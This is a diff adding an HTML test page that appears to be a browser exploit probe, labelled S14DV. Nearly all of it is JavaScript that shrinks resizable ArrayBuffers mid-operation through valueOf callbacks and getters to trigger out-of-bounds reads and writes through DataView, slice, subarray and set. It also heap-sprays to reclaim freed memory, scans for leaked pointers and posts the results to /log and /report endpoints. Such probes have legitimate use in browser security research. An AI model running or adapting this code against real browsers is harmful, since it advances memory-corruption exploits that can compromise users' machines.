@@ -1,0 +1,331 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S14DV</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px;white-space:pre"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent+=s+"\n";}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function f2hex(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S14DV: DataView/slice/subarray OOB after RAB shrink ===");
+
+// === DA: DataView read after RAB shrink ===
+L("--- DA: DataView + RAB shrink ---");
+try{
+  var rab = new ArrayBuffer(256, {maxByteLength: 256});
+  var u8 = new Uint8Array(rab);
+  for(var i=0;i<256;i++) u8[i] = 0xAA;
+
+  var dv = new DataView(rab);
+  L("DA: dv.byteLength before shrink = "+dv.byteLength);
+
+  rab.resize(8);
+  L("DA: rab.byteLength after shrink = "+rab.byteLength);
+
+  // Does DataView auto-track?
+  try{
+    L("DA: dv.byteLength after shrink = "+dv.byteLength);
+  }catch(e2){L("DA: dv.byteLength err: "+e2.message);}
+
+  // Try reading beyond shrunken boundary
+  for(var off=0;off<256;off+=8){
+    try{
+      var val = dv.getFloat64(off, true);
+      if(off >= 8){
+        L("DA: *** OOB READ at offset "+off+": "+f2hex(val)+" ***");
+      }else{
+        L("DA: in-bounds offset "+off+": "+f2hex(val));
+      }
+    }catch(e2){
+      if(off===8 || off===16){
+        L("DA: getFloat64("+off+") throws: "+e2.message);
+      }
+      if(off===8) L("DA: DataView correctly bounds-checks after shrink");
+      break;
+    }
+  }
+}catch(e){L("DA: "+e.message);}
+
+// === DB: DataView with explicit byteLength (not auto-tracking) ===
+L("--- DB: DataView explicit length + shrink ---");
+try{
+  var rab2 = new ArrayBuffer(256, {maxByteLength: 256});
+  var u82 = new Uint8Array(rab2);
+  for(var i=0;i<256;i++) u82[i] = 0xBB;
+
+  // DataView with explicit byteOffset and byteLength
+  var dv2 = new DataView(rab2, 0, 256);
+  L("DB: dv2.byteLength = "+dv2.byteLength+" (explicit)");
+
+  rab2.resize(8);
+  L("DB: rab2.byteLength after shrink = "+rab2.byteLength);
+
+  try{
+    L("DB: dv2.byteLength after shrink = "+dv2.byteLength);
+  }catch(e2){L("DB: dv2.byteLength err: "+e2.message);}
+
+  for(var off=0;off<256;off+=8){
+    try{
+      var val = dv2.getFloat64(off, true);
+      if(off >= 8){
+        L("DB: *** OOB at "+off+": "+f2hex(val)+" ***");
+      }
+    }catch(e2){
+      if(off<=16) L("DB: getFloat64("+off+") throws: "+e2.message);
+      break;
+    }
+  }
+}catch(e){L("DB: "+e.message);}
+
+// === DC: TypedArray.slice with valueOf shrink ===
+L("--- DC: TypedArray.slice + valueOf shrink ---");
+try{
+  var rab3 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta3 = new Uint8Array(rab3);
+  for(var i=0;i<256;i++) ta3[i] = 0xCC;
+
+  var evilStart = {valueOf: function(){
+    L("DC: valueOf fired, shrinking 256->8");
+    rab3.resize(8);
+    return 0;
+  }};
+
+  var sliced = ta3.slice(evilStart, 256);
+  L("DC: sliced.length="+sliced.length+" sliced.byteLength="+sliced.byteLength);
+
+  if(sliced.length > 8){
+    L("DC: *** SLICE RETURNED MORE THAN 8 BYTES ***");
+    var hex="";
+    for(var i=0;i<Math.min(64,sliced.length);i++) hex+=hexbyte(sliced[i]);
+    L("DC: first 64B: "+hex);
+
+    // Check bytes beyond 8
+    var ccCount=0, zeroCount=0, otherCount=0;
+    for(var i=8;i<sliced.length;i++){
+      if(sliced[i]===0xCC) ccCount++;
+      else if(sliced[i]===0) zeroCount++;
+      else otherCount++;
+    }
+    L("DC: beyond 8: 0xCC="+ccCount+" zeros="+zeroCount+" other="+otherCount);
+    if(otherCount>0){
+      L("DC: *** NON-ZERO NON-PATTERN DATA — HEAP LEAK ***");
+      for(var i=8;i<sliced.length;i++){
+        if(sliced[i]!==0xCC && sliced[i]!==0){
+          var hex2="";
+          for(var j=Math.max(0,i-4);j<Math.min(sliced.length,i+12);j++) hex2+=hexbyte(sliced[j]);
+          L("DC: around offset "+i+": "+hex2);
+          break;
+        }
+      }
+    }
+  }else{
+    L("DC: slice correctly bounded to "+sliced.length+" bytes");
+  }
+}catch(e){L("DC: "+e.message);}
+
+// === DD: TypedArray.slice with valueOf shrink (end param) ===
+L("--- DD: slice end valueOf shrink ---");
+try{
+  var rab4 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta4 = new Float64Array(rab4); // 32 elements
+  for(var i=0;i<32;i++) ta4[i] = i * 1.1;
+
+  var evilEnd = {valueOf: function(){
+    L("DD: end valueOf, shrinking 256->8");
+    rab4.resize(8);
+    return 32; // original length
+  }};
+
+  var sliced2 = ta4.slice(0, evilEnd);
+  L("DD: sliced.length="+sliced2.length);
+
+  if(sliced2.length > 1){
+    L("DD: *** SLICE HAS "+sliced2.length+" ELEMENTS ***");
+    for(var i=0;i<sliced2.length;i++){
+      var expected = i * 1.1;
+      if(sliced2[i] !== expected && !isNaN(sliced2[i]) && sliced2[i] !== 0){
+        L("DD: *** ["+i+"] unexpected: "+f2hex(sliced2[i])+" ***");
+      }else{
+        L("DD: ["+i+"]="+sliced2[i]+" hex="+f2hex(sliced2[i]));
+      }
+    }
+  }
+}catch(e){L("DD: "+e.message);}
+
+// === DE: TypedArray.subarray + shrink ===
+L("--- DE: subarray + shrink ---");
+try{
+  var rab5 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta5 = new Uint8Array(rab5);
+  for(var i=0;i<256;i++) ta5[i] = 0xDD;
+
+  var sub = ta5.subarray(0, 256);
+  L("DE: sub.length before shrink = "+sub.length);
+
+  rab5.resize(8);
+  L("DE: rab5.byteLength = "+rab5.byteLength);
+  L("DE: sub.length after shrink = "+sub.length);
+  L("DE: sub.byteLength after shrink = "+sub.byteLength);
+
+  // Try indexed access beyond shrunken boundary
+  var oobVals = [];
+  for(var i=0;i<256;i++){
+    var v = sub[i];
+    if(v !== undefined && i >= 8){
+      oobVals.push({idx:i, val:v});
+    }
+  }
+  L("DE: OOB non-undefined values: "+oobVals.length);
+  if(oobVals.length > 0){
+    L("DE: *** OOB READ VIA SUBARRAY ***");
+    for(var i=0;i<Math.min(10,oobVals.length);i++){
+      L("DE: sub["+oobVals[i].idx+"]=0x"+hexbyte(oobVals[i].val));
+    }
+  }
+}catch(e){L("DE: "+e.message);}
+
+// === DF: DataView valueOf offset shrink ===
+L("--- DF: DataView getFloat64 valueOf offset + shrink ---");
+try{
+  var rab6 = new ArrayBuffer(256, {maxByteLength: 256});
+  var u86 = new Uint8Array(rab6);
+  for(var i=0;i<256;i++) u86[i] = 0xEE;
+
+  var dv3 = new DataView(rab6);
+
+  // spray objects after shrink to fill freed memory
+  var evilOffset = {valueOf: function(){
+    L("DF: offset valueOf, shrinking 256->8, spraying");
+    rab6.resize(8);
+    // Heavy spray to reclaim freed backing store memory
+    for(var j=0;j<500;j++){
+      var tmp = new ArrayBuffer(256);
+      var tu = new Uint8Array(tmp);
+      for(var k=0;k<256;k++) tu[k] = 0x41 + (k % 26);
+    }
+    return 100; // read from offset 100 (beyond 8-byte boundary)
+  }};
+
+  try{
+    var val = dv3.getFloat64(evilOffset, true);
+    L("DF: *** OOB READ! getFloat64(100) = "+f2hex(val)+" ***");
+  }catch(e2){
+    L("DF: getFloat64 throws: "+e2.message);
+  }
+}catch(e){L("DF: "+e.message);}
+
+// === DG: Int32Array.slice + heavy spray between valueOf and copy ===
+L("--- DG: Int32Array.slice + spray ---");
+try{
+  var rab7 = new ArrayBuffer(1024, {maxByteLength: 1024});
+  var ta7 = new Int32Array(rab7); // 256 elements
+  for(var i=0;i<256;i++) ta7[i] = 0x41414141;
+
+  var sprayStart = {valueOf: function(){
+    L("DG: valueOf, shrinking 1024->4, spraying 1024B objects");
+    rab7.resize(4);
+    // Spray to reclaim freed 1024-byte region
+    var sprayed = [];
+    for(var j=0;j<2000;j++){
+      var tmp = new ArrayBuffer(1024);
+      var tu = new Uint32Array(tmp);
+      for(var k=0;k<256;k++) tu[k] = 0xDEADBEEF;
+      sprayed.push(tmp);
+    }
+    // Also spray JS objects with pointers
+    for(var j=0;j<1000;j++){
+      sprayed.push({
+        a: new ArrayBuffer(64),
+        b: [1,2,3,4,5],
+        c: "SPRAY_STRING_" + j,
+        d: function(){return j;}
+      });
+    }
+    return 0;
+  }};
+
+  var sliced3 = ta7.slice(sprayStart, 256);
+  L("DG: sliced.length="+sliced3.length);
+
+  if(sliced3.length > 1){
+    // Check for non-0x41414141 data
+    var origCount=0, deadbeefCount=0, otherCount=0, zeroCount=0;
+    var interesting = [];
+    for(var i=0;i<sliced3.length;i++){
+      if(sliced3[i] === 0x41414141) origCount++;
+      else if(sliced3[i] === (0xDEADBEEF|0)) deadbeefCount++;
+      else if(sliced3[i] === 0) zeroCount++;
+      else{
+        otherCount++;
+        if(interesting.length < 20) interesting.push({idx:i, val:sliced3[i]});
+      }
+    }
+    L("DG: original="+origCount+" deadbeef="+deadbeefCount+" zero="+zeroCount+" other="+otherCount);
+    if(deadbeefCount > 0) L("DG: *** SPRAY DATA IN SLICE — OOB READ ***");
+    if(otherCount > 0){
+      L("DG: *** UNKNOWN DATA — POSSIBLE HEAP POINTERS ***");
+      for(var i=0;i<interesting.length;i++){
+        L("DG: ["+interesting[i].idx+"] = 0x"+(interesting[i].val>>>0).toString(16));
+      }
+    }
+  }
+}catch(e){L("DG: "+e.message);}
+
+// === DH: TypedArray.set destination resize via source getter ===
+L("--- DH: TypedArray.set dst shrink via source ---");
+try{
+  var rabDst = new ArrayBuffer(256, {maxByteLength: 256});
+  var dst = new Uint8Array(rabDst);
+  for(var i=0;i<256;i++) dst[i] = 0;
+
+  // Source object whose element getter shrinks destination
+  var source2 = {length: 64};
+  var dstShrunk = false;
+  for(var i=0;i<64;i++){
+    (function(idx){
+      Object.defineProperty(source2, String(idx), {
+        enumerable: true,
+        get: function(){
+          if(!dstShrunk && idx === 2){
+            dstShrunk = true;
+            L("DH: source[2] getter, shrinking dst 256->4");
+            rabDst.resize(4);
+          }
+          return 0xFF;
+        }
+      });
+    })(i);
+  }
+
+  try{
+    dst.set(source2);
+    L("DH: set completed without error");
+  }catch(e2){
+    L("DH: set threw: "+e2.message);
+  }
+
+  L("DH: rabDst.byteLength="+rabDst.byteLength);
+
+  // Check if 0xFF was written beyond 4-byte boundary
+  rabDst.resize(256);
+  var check = new Uint8Array(rabDst);
+  var ffBeyond = 0;
+  for(var i=4;i<256;i++) if(check[i]===0xFF) ffBeyond++;
+  L("DH: 0xFF bytes beyond offset 4 after regrow: "+ffBeyond);
+  if(ffBeyond > 0) L("DH: *** OOB WRITE VIA SET ***");
+}catch(e){L("DH: "+e.message);}
+
+S("DONE");
+L("=== S14DV DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s14dv"}');}catch(e){}
+}
+</script>
+</body>
+</html>
